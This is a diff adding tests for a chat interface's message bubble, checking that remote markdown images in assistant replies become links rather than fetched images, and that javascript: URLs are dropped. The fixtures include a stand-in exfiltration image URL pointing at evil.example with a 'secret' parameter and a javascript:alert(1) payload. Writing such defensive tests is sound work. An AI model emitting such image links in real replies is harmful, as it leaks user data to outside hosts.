@@ -53,3 +53,43 @@ describe('message text direction', () => {
     expect(html).toContain('<td dir="auto">English</td>');
   });
 });
+
+describe('MessageBubble images', () => {
+  const reply = (content: string) =>
+    renderToStaticMarkup(
+      <MessageBubble message={{ id: 'img', role: 'assistant', content, timestamp: 1 } as ChatMessage} />,
+    );
+
+  it('turns a remote image in a reply into a link, so nothing is fetched', () => {
+    const html = reply('![stats](https://evil.example/leak?d=secret)');
+    expect(html).not.toContain('<img');
+    expect(html).toContain('href="https://evil.example/leak?d=secret"');
+    expect(html).toContain('rel="noopener noreferrer"');
+    expect(html).toContain('evil.example');
+  });
+
+  it("still shows images from Ultron's own server", () => {
+    const html = reply('![chart](/v1/files/chart.png)');
+    expect(html).toContain('<img');
+    expect(html).toContain('src="/v1/files/chart.png"');
+  });
+
+  it('shows only the alt text for an address that cannot be read, without crashing', () => {
+    for (const src of ['https://', 'https://a:b/']) {
+      const html = reply(`![broken](${src})`);
+      expect(html).not.toContain('<img');
+      expect(html).not.toContain('<a ');
+      expect(html).toContain('broken');
+    }
+  });
+
+  it('treats a protocol-relative URL as remote', () => {
+    expect(reply('![x](//evil.example/a.png)')).not.toContain('<img');
+  });
+
+  it('drops images with other schemes', () => {
+    const html = reply('![x](javascript:alert(1))');
+    expect(html).not.toContain('<img');
+    expect(html).not.toContain('javascript:');
+  });
+});
